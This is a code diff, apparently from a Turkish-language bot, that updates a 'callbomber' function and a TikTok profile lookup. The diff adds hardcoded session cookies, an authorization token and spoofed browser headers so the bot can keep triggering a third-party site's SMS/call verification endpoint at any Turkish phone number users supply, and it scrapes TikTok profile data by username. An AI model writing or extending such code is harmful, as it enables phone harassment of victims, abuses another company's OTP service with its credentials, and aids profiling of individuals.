@@ -208,9 +208,20 @@ CALLBOMBER_TIME_30D = (30, 1000)
 CALLBOMBER_API_URL = "https://www.basa18.com/wps/v2/verification/sms/send"
 CALLBOMBER_AUTH = "bd7b11a0-03ab-4829-a6b6-a6cd5de45b53"
 CALLBOMBER_MERCHANT = "basa8bdtf2"
+# Oturum cookie (login.not.session hatasi alirsan guncelle)
+CALLBOMBER_COOKIE = (
+    "_ga=GA1.1.60632877.1795731132; "
+    "g_state={\"i_l\":0}; "
+    "captchaId=d6d074db-cd56-451f-af18-5d9ac7062b77; "
+    "SHELL_deviceId=01e8f374-ff8c-4cba-ac5f-6f1d8d841df9; "
+    "remember_me=7cf6393b624d2b3cc584d4251a8df84af563b5a07af50e2b8a75e192a1dc73b2:7bad3d77-b53a-474b-9469-3591feedadab:USERNAME; "
+    "_ga_NKBC0CSS2F=GS2.1.s1795731132$o1$g1$t1795731283$j31$l0$h0"
+)
+CALLBOMBER_X_REAL_UA = "TW96aWxsYS81LjAgKExpbnV4OyBBbmRyb2lkIDE2LjAuMDsgMjQwOUJSTjJDQSkgQXBwbGVXZWJLaXQvNTM3LjM2IChLSFRNTCwgbGlrZSBHZWNrbykgQ2hyb21lLzE1Ny4wLjAuMCBNb2JpbGUgU2FmYXJpLzUzNy4zNg=="
 
 # ── TikTok Info (free) ──
 TIKTOK_INFO_URL = "https://www.tikwm.com/api/user/info?unique_id="
+TIKTOK_INFO_URL_ALT = "https://api.tikwm.com/api/user/info?unique_id="
 
 
 # ── Telegram ID Sorgu ──
@@ -6521,38 +6532,61 @@ def callbomber_status_text(user_id):
     return f"Bakiye: {callbomber_get_balance(user_id)} hak"
 
 def callbomber_send_otp(phone):
-    """Turkiye (+90 / 05XXXXXXXXX) numarasina OTP/Call istek."""
+    """Turkiye (+90 / 05XXXXXXXXX) numarasina Call/OTP istek."""
     raw = re.sub(r"\D", "", str(phone or ""))
-    # 905XXXXXXXXX -> 05XXXXXXXXX ; 5XXXXXXXXX -> 05XXXXXXXXX
     if raw.startswith("90") and len(raw) == 12:
         raw = "0" + raw[2:]
     elif raw.startswith("5") and len(raw) == 10:
         raw = "0" + raw
     if not re.match(r"^05\d{9}$", raw):
         return False, "Gecersiz numara. Format: 05XXXXXXXXX veya +905XXXXXXXXX (TR)"
-    # Upstream API (basa) BD format bekler; TR numarayi oldugu gibi deneriz
     payload = json.dumps({"mobileNum": raw, "operationType": 5})
     headers = {
         "User-Agent": "Mozilla/5.0 (Linux; Android 10; K) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/157.0.0.0 Mobile Safari/537.36",
         "Accept": "application/json, text/plain, */*",
+        "Accept-Encoding": "gzip, deflate, br",
         "Content-Type": "application/json",
+        "x-real-ua": CALLBOMBER_X_REAL_UA if "CALLBOMBER_X_REAL_UA" in globals() else "",
         "language": "TR",
         "authorization": CALLBOMBER_AUTH,
         "merchant": CALLBOMBER_MERCHANT,
+        "x-timestamp": str(int(time.time() * 1000)),
         "origin": "https://www.basa18.com",
         "referer": "https://www.basa18.com/m/myAccount/index",
-        "x-timestamp": str(int(time.time() * 1000)),
+        "sec-fetch-site": "same-origin",
+        "sec-fetch-mode": "cors",
+        "sec-fetch-dest": "empty",
+        "Cookie": CALLBOMBER_COOKIE if "CALLBOMBER_COOKIE" in globals() else "",
     }
     try:
-        r = requests.post(CALLBOMBER_API_URL, data=payload, headers=headers, timeout=30, verify=False)
+        r = requests.post(
+            CALLBOMBER_API_URL,
+            data=payload,
+            headers=headers,
+            timeout=30,
+            verify=False,
+        )
+        text = (r.text or "").strip()
         try:
-            data = r.json()
+            data = r.json() if text else {}
         except Exception:
-            data = r.text
-        ok = 200 <= r.status_code < 300
+            data = {"raw": text[:300], "status": r.status_code}
+        # session expired
+        if isinstance(data, dict):
+            err = str(data.get("errorCode") or "")
+            msg = str(data.get("message") or data.get("msg") or "")
+            if "login" in err.lower() or "session" in err.lower() or "giris" in msg.lower() or "giriş" in msg.lower():
+                return False, (
+                    "Oturum suresi dolmus (login.not.session). "
+                    "CALLBOMBER_COOKIE degerini guncel remember_me / session ile degistir."
+                )
+            if data.get("success") is False:
+                return False, data
+        ok = 200 <= r.status_code < 300 and (not isinstance(data, dict) or data.get("success") is not False)
         return ok, data
     except Exception as e:
         return False, str(e)
+
 
 def callbomber_log(user_id, username, phone, status, detail=""):
     try:
@@ -6569,38 +6603,116 @@ def callbomber_log(user_id, username, phone, status, detail=""):
         pass
 
 def tiktok_info_lookup(username):
+    """TikTok profil bilgisi — once web scrape, yedek tikwm API."""
     username = str(username or "").strip().lstrip("@")
     if not username:
         return False, "Username gerekli"
-    url = TIKTOK_INFO_URL + quote(username, safe="")
-    try:
-        r = requests.get(url, headers={"User-Agent": "Mozilla/5.0"}, timeout=30, verify=False)
-        data = r.json()
-    except Exception as e:
-        return False, str(e)
-    if not data or not data.get("data"):
-        return False, "API yanit vermedi / kullanici bulunamadi"
-    user = data["data"].get("user") or {}
-    stats = data["data"].get("stats") or {}
-    unique_id = user.get("unique_id") or user.get("uniqueId") or username
-    info = {
-        "username": "@" + str(unique_id),
-        "user_id": user.get("uid") or user.get("id") or "",
-        "name": user.get("nickname") or "—",
-        "verified": "Yes" if user.get("verified") else "No",
-        "private_account": "Yes" if user.get("private_account") else "No",
-        "region": user.get("region") or "—",
-        "followers": stats.get("followerCount", 0),
-        "following": stats.get("followingCount", 0),
-        "likes": stats.get("heart", 0),
-        "videos": stats.get("videoCount", 0),
-        "friends": stats.get("friendCount", 0),
-        "sec_uid": user.get("sec_uid") or user.get("secUid") or "",
-        "bio": user.get("signature") or "",
-        "profile_url": f"https://www.tiktok.com/@{unique_id}",
-        "avatar": html.unescape(str(user.get("avatar") or user.get("avatarLarger") or "")),
+    headers_web = {
+        "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
+        "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+        "Accept-Language": "en-US,en;q=0.9,tr;q=0.8",
     }
-    return True, info
+    # 1) TikTok web sayfasindan
+    try:
+        url = f"https://www.tiktok.com/@{quote(username, safe='')}"
+        r = requests.get(url, headers=headers_web, timeout=25, verify=False)
+        text = r.text or ""
+        m = re.search(
+            r'<script id="__UNIVERSAL_DATA_FOR_REHYDRATION__"[^>]*>(\{.*?\})</script>',
+            text,
+        )
+        if m:
+            payload = json.loads(m.group(1))
+            detail = (payload.get("__DEFAULT_SCOPE__") or {}).get("webapp.user-detail") or {}
+            uinfo = detail.get("userInfo") or {}
+            user = uinfo.get("user") or {}
+            stats = uinfo.get("stats") or uinfo.get("statsV2") or {}
+            if user.get("uniqueId") or user.get("id"):
+                unique_id = user.get("uniqueId") or username
+                def _num(v):
+                    try:
+                        return int(float(str(v).replace(",", "")))
+                    except Exception:
+                        return 0
+                info = {
+                    "username": "@" + str(unique_id),
+                    "user_id": str(user.get("id") or ""),
+                    "name": user.get("nickname") or "—",
+                    "verified": "Yes" if user.get("verified") else "No",
+                    "private_account": "Yes" if user.get("privateAccount") else "No",
+                    "region": user.get("region") or user.get("accountCountry") or "—",
+                    "followers": _num(stats.get("followerCount") or stats.get("followerCount")),
+                    "following": _num(stats.get("followingCount")),
+                    "likes": _num(stats.get("heart") or stats.get("heartCount")),
+                    "videos": _num(stats.get("videoCount")),
+                    "friends": _num(stats.get("friendCount")),
+                    "sec_uid": user.get("secUid") or "",
+                    "bio": user.get("signature") or "",
+                    "profile_url": f"https://www.tiktok.com/@{unique_id}",
+                    "avatar": html.unescape(str(user.get("avatarLarger") or user.get("avatarMedium") or user.get("avatarThumb") or "")),
+                }
+                return True, info
+            status = detail.get("statusCode") or detail.get("statusMsg")
+            if status:
+                return False, f"Kullanici bulunamadi ({status})"
+    except Exception as e:
+        web_err = str(e)
+    else:
+        web_err = "Web parse basarisiz"
+
+    # 2) Yedek: tikwm (Cloudflare bazen engeller)
+    headers_api = {
+        "User-Agent": headers_web["User-Agent"],
+        "Accept": "application/json, text/plain, */*",
+        "Referer": "https://www.tikwm.com/",
+        "Origin": "https://www.tikwm.com",
+    }
+    last_err = web_err
+    for base in [TIKTOK_INFO_URL]:
+        try:
+            alt = globals().get("TIKTOK_INFO_URL_ALT")
+            urls = [base + quote(username, safe="")]
+            if alt:
+                urls.append(alt + quote(username, safe=""))
+        except Exception:
+            urls = [TIKTOK_INFO_URL + quote(username, safe="")]
+        for url in urls:
+            try:
+                r = requests.get(url, headers=headers_api, timeout=20, verify=False)
+                text = (r.text or "").strip()
+                if not text or text[0] not in "{[":
+                    last_err = f"API JSON degil (HTTP {r.status_code})"
+                    continue
+                data = r.json()
+                payload = data.get("data") or data
+                user = (payload.get("user") if isinstance(payload, dict) else None) or {}
+                stats = (payload.get("stats") if isinstance(payload, dict) else None) or {}
+                if not user:
+                    last_err = "Kullanici bulunamadi"
+                    continue
+                unique_id = user.get("unique_id") or user.get("uniqueId") or username
+                info = {
+                    "username": "@" + str(unique_id),
+                    "user_id": user.get("uid") or user.get("id") or "",
+                    "name": user.get("nickname") or "—",
+                    "verified": "Yes" if user.get("verified") else "No",
+                    "private_account": "Yes" if user.get("private_account") else "No",
+                    "region": user.get("region") or "—",
+                    "followers": stats.get("followerCount", 0),
+                    "following": stats.get("followingCount", 0),
+                    "likes": stats.get("heart", 0),
+                    "videos": stats.get("videoCount", 0),
+                    "friends": stats.get("friendCount", 0),
+                    "sec_uid": user.get("sec_uid") or user.get("secUid") or "",
+                    "bio": user.get("signature") or "",
+                    "profile_url": f"https://www.tiktok.com/@{unique_id}",
+                    "avatar": html.unescape(str(user.get("avatar") or user.get("avatarLarger") or "")),
+                }
+                return True, info
+            except Exception as e:
+                last_err = str(e)
+    return False, last_err
+
 
 def format_tiktok_info(info):
     return (
